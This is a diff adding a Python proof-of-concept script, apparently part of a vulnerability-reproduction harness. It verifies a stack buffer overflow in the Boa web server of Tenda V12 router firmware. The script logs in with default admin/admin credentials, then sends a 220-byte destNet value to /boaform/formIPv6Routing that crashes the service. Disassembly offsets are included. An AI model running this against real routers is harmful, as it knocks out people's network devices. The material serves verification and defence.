@@ -1,0 +1,286 @@
+#!/usr/bin/env python3
+"""VULN-v12-cmdi1-formipv6route -- Tenda V12 V56.1.1.11 /boaform/formIPv6Routing stack buffer overflow.
+
+Component: vendor Boa (Boa/0.93.15, /bin/boa, unmodified MIPS32 big-endian binary)
+Handler  : formIPv6Route @ 0x4b478c (registered by boaFormDefine as /boaform/formIPv6Routing,
+           call site 0x4257d4)
+
+Root cause (static, from work/rootfs/bin/boa):
+  formIPv6Route reads the request parameter "destNet" with boaGetVar and copies it
+  with strcpy() into a 93-byte local buffer (memset(fp+0xac, 0, 0x5d) at 0x4b47c8),
+  with no length check:
+
+      0x4b4c4c  addiu $t8, $fp, 0xac      ; dst = fp+0xac (93-byte buffer, memset 0x5d)
+      0x4b4c50  move  $a0, $t8
+      0x4b4c54  lw    $a1, 0x24($fp)      ; boaGetVar(req,"destNet","")
+      0x4b4c58  lw    $t8, -0x6efc($gp)   ; GOT[strcpy] (0x4cf420)
+      0x4b4c60  jalr  $t9                 ; strcpy(fp+0xac, destNet)
+
+  formIPv6Route allocates a 0x190-byte frame:
+      0x4b4798  addiu $sp, $sp, -0x190
+      0x4b479c  sw    $ra, 0x18c($sp)
+      0x4b47a0  sw    $fp, 0x188($sp)
+  so the saved $fp is 0x188-0xac = 0xdc (220) bytes after the copy destination and the
+  saved $ra is 0x18c-0xac = 0xe0 (224) bytes after it (the 93-byte buffer is already
+  overrun by a 94-byte value; 220 bytes are needed to reach the saved frame).
+
+Reachability (same handler):
+  - "delV6Route" empty and "delAllV6Route" empty are required to fall through to the
+    destNet block (0x4b4a80 beqz -> 0x4b4c10)
+  - then boaGetVar("destNet") -> strcpy(fp+0xac, value) (0x4b4c60) with no gating flag
+
+Observed behaviour on this image (each run against a fresh container):
+  destNet=219 bytes -> HTTP 301, Boa stays alive (NUL ends one byte before saved $fp)
+  destNet=220 bytes -> response then Boa dies (NUL lands on saved $fp at fp+0x188;
+                       the corrupted frame pointer makes the function return crash)
+  after the trigger, GET /admin/login.asp fails (connection refused / reset)
+
+Prerequisites: admin session (Boa remembers the auth by source IP, no cookie) with the
+default credentials admin/admin.
+
+Usage:
+    python3 poc/vuln-v12-cmdi1-formipv6route.py --target http://127.0.0.1:56865
+    python3 poc/vuln-v12-cmdi1-formipv6route.py --target 127.0.0.1 --port 56865
+
+The container must be freshly started: the trigger kills Boa, and the image's supervisor
+does not bring it back on its own.  Every request carries the X-Repro-Nonce header
+(from $REPRO_NONCE) so the captured pcap is bound to this verification run.
+"""
+
+import argparse
+import json
+import os
+import socket
+import sys
+import time
+import traceback
+import urllib.parse
+
+DEFAULT_USER = "admin"
+DEFAULT_PASS = "admin"
+
+PATH = "/boaform/formIPv6Routing"
+FIELD = "destNet"
+# no gating flag needed: the destNet strcpy runs on any destNet value
+GATE = {}
+CONTROL_VALUE = "::1"
+SUBMIT_URL = "/ipv6Routing.asp"
+
+# offsets from the strcpy destination (fp+0xac) to the saved frame slots
+OFF_SAVED_FP = 0xdc   # 220 bytes  (0x188 - 0xac)
+OFF_SAVED_RA = 0xe0   # 224 bytes  (0x18c - 0xac)
+TRIGGER_LEN = OFF_SAVED_FP        # 220 -> NUL lands on the saved $fp
+SAFE_LEN = OFF_SAVED_FP - 1       # 219 -> NUL ends one byte short of $fp
+
+
+def nonce():
+    """Nonce of this verification run (set by repro-verify.sh / capture-pcap.sh)."""
+    return os.environ.get("REPRO_NONCE", "").strip()
+
+
+class Resp:
+    def __init__(self, raw):
+        self.raw = raw
+        self.status = None
+        self.headers = {}
+        self.body = raw
+        if raw.startswith(b"HTTP/"):
+            head, _, body = raw.partition(b"\r\n\r\n")
+            self.body = body
+            lines = head.split(b"\r\n")
+            parts = lines[0].split(b" ")
+            if len(parts) >= 2 and parts[1].isdigit():
+                self.status = int(parts[1])
+            for ln in lines[1:]:
+                if b":" in ln:
+                    k, v = ln.split(b":", 1)
+                    self.headers[k.decode("latin1").strip().lower()] = \
+                        v.decode("latin1").strip()
+
+    @property
+    def location(self):
+        return self.headers.get("location", "")
+
+    def text(self, limit=200):
+        return self.body[:limit].decode("latin1", "replace").replace("\n", " ")
+
+
+def http_raw(host, port, method, path, headers=None, body=b"", timeout=8):
+    """One HTTP/1.0 request on a fresh socket, no proxy, X-Repro-Nonce attached."""
+    hdrs = {
+        "Host": "%s:%s" % (host, port),
+        "Connection": "close",
+    }
+    if nonce():
+        hdrs["X-Repro-Nonce"] = nonce()
+    for k, v in (headers or {}).items():
+        hdrs[k] = v
+    if body:
+        hdrs["Content-Length"] = str(len(body))
+    req = ("%s %s HTTP/1.0\r\n" % (method, path)).encode("latin1")
+    for k, v in hdrs.items():
+        req += ("%s: %s\r\n" % (k, v)).encode("latin1")
+    req += b"\r\n" + body
+    try:
+        with socket.create_connection((host, port), timeout=timeout) as s:
+            s.settimeout(timeout)
+            s.sendall(req)
+            data = b""
+            while True:
+                try:
+                    chunk = s.recv(65536)
+                except socket.timeout:
+                    break
+                if not chunk:
+                    break
+                data += chunk
+        return Resp(data), None
+    except Exception as e:
+        return None, "%s: %s" % (type(e).__name__, e)
+
+
+def post_form(host, port, path, fields, timeout=10):
+    body = urllib.parse.urlencode(fields, encoding="latin1").encode("latin1")
+    return http_raw(host, port, "POST", path,
+                    headers={"Content-Type": "application/x-www-form-urlencoded"},
+                    body=body, timeout=timeout)
+
+
+def login(host, port, user, password):
+    return post_form(host, port, "/boaform/admin/formLogin",
+                     {"save": "Login", "username": user, "password": password,
+                      "timezone": "0", "dst_enabled": "0",
+                      "submit-url": "/admin/login.asp"})
+
+
+def is_alive(host, port, timeout=2.0):
+    r, err = http_raw(host, port, "GET", "/admin/login.asp", timeout=timeout)
+    return bool(r is not None and r.status == 200)
+
+
+class Checks:
+    def __init__(self):
+        self.items = []
+
+    def add(self, name, ok, evidence=""):
+        ok = bool(ok)
+        self.items.append({"name": name, "ok": ok, "evidence": str(evidence)[:400]})
+        print(("[PASS] " if ok else "[FAIL] ") + name +
+              (": " + str(evidence)[:400] if evidence else ""))
+        return ok
+
+    @property
+    def all_ok(self):
+        return bool(self.items) and all(i["ok"] for i in self.items)
+
+
+def finish(verdict, evidence, code=None):
+    verdict = verdict if verdict in ("PASS", "FAIL", "UNVERIFIED") else "UNVERIFIED"
+    evidence = str(evidence).replace("\n", " ").strip()
+    if verdict == "PASS" and not evidence:
+        verdict, evidence = "FAIL", "PASS 缺少证据说明"
+    print("REPRO_VERDICT: %s %s" % (verdict, evidence))
+    if code is None:
+        code = 0 if verdict == "PASS" else (4 if verdict == "UNVERIFIED" else 1)
+    sys.exit(code)
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True, help="host or http://host:port")
+    ap.add_argument("--port", type=int, default=None)
+    ap.add_argument("--user", default=DEFAULT_USER)
+    ap.add_argument("--password", default=DEFAULT_PASS)
+    ap.add_argument("--json", action="store_true")
+    args = ap.parse_args()
+
+    host, port = args.target, args.port
+    if "://" in host:
+        host = host.split("://", 1)[1]
+    if port is None and host.count(":") == 1:
+        host, p = host.rsplit(":", 1)
+        port = int(p)
+    if port is None:
+        port = 80
+    host = host.strip("/")
+    print("target=%s port=%s path=%s field=%s" % (host, port, PATH, FIELD))
+
+    checks = Checks()
+
+    # --- 0. baseline: the service answers the login page -------------------
+    if not checks.add("基线：/admin/login.asp HTTP 200（Boa 在线）", is_alive(host, port)):
+        finish("FAIL", "Boa 未在 %s:%s 响应登录页（服务未就绪或已崩溃）" % (host, port))
+
+    # --- 1. admin session (Boa tracks authorisation by client IP) ----------
+    r, err = login(host, port, args.user, args.password)
+    st = r.status if r is not None else 0
+    checks.add("登录 admin/admin 成功",
+               r is not None and st in (200, 301, 302),
+               "HTTP %s location=%s %s" % (st, r.location if r else "", err or ""))
+
+    # --- 2. control: a short destNet is accepted and Boa survives -----
+    fields = dict(GATE)
+    fields[FIELD] = CONTROL_VALUE
+    fields["submit-url"] = SUBMIT_URL
+    r, err = post_form(host, port, PATH, fields)
+    st = r.status if r is not None else 0
+    ok_control = (r is not None and st in (200, 301, 302) and is_alive(host, port))
+    checks.add("对照：%s=%s（%d 字节）→ HTTP %s 且 Boa 存活"
+               % (FIELD, CONTROL_VALUE, len(CONTROL_VALUE), st),
+               ok_control, "HTTP %s location=%s body=%r %s"
+               % (st, r.location if r else "", r.text(80) if r else "", err or ""))
+
+    # --- 3. control at the boundary: 219 bytes (NUL ends at fp+0x187) ------
+    fields = dict(GATE)
+    fields[FIELD] = "A" * SAFE_LEN
+    fields["submit-url"] = SUBMIT_URL
+    r, err = post_form(host, port, PATH, fields)
+    st = r.status if r is not None else 0
+    ok_safe = (r is not None and st in (200, 301, 302) and is_alive(host, port))
+    checks.add("对照：%s=%d 字节（差 1 字节到 saved $fp@fp+0x188）→ HTTP %s 且 Boa 存活"
+               % (FIELD, SAFE_LEN, st),
+               ok_safe, "HTTP %s location=%s %s"
+               % (st, r.location if r else "", err or ""))
+
+    # --- 4. trigger: 220 bytes -> NUL lands on saved $fp (fp+0x188) --------
+    fields = dict(GATE)
+    fields[FIELD] = "A" * TRIGGER_LEN
+    fields["submit-url"] = SUBMIT_URL
+    r, err = post_form(host, port, PATH, fields)
+    st = r.status if r is not None else 0
+    # The handler answers (redirect) and then dies when restoring the corrupted frame.
+    dead = False
+    probe = []
+    for _ in range(3):
+        if not is_alive(host, port, timeout=1.5):
+            dead = True
+            probe.append("connect-failed")
+            break
+        probe.append("alive")
+        time.sleep(0.5)
+    checks.add("触发：%s=%d 字节（NUL 落在 saved $fp@fp+0x188）→ Boa 进程死亡"
+               % (FIELD, TRIGGER_LEN),
+               dead, "trigger HTTP %s probes=%s err=%s" % (st, ",".join(probe), err or ""))
+
+    if args.json:
+        print(json.dumps({"checks": checks.items}, ensure_ascii=False, indent=2))
+
+    ok = checks.all_ok
+    evidence = (
+        "formIPv6Route strcpy@0x4b4c60(fp+0xac, boaGetVar 'destNet') frame=0x190 "
+        "saved $fp@0x188/$ra@0x18c; control ::1 and 219B -> HTTP 301 alive; "
+        "trigger 220B -> Boa dies, later GET /admin/login.asp connect-failed"
+    )
+    finish("PASS" if ok else "FAIL", evidence if ok else
+           "formIPv6Route overflow check failed: " + "; ".join(
+               i["name"] for i in checks.items if not i["ok"]))
+
+
+if __name__ == "__main__":
+    try:
+        main()
+    except SystemExit:
+        raise
+    except Exception as e:
+        traceback.print_exc()
+        finish("FAIL", "PoC 异常: %s: %s" % (type(e).__name__, e))
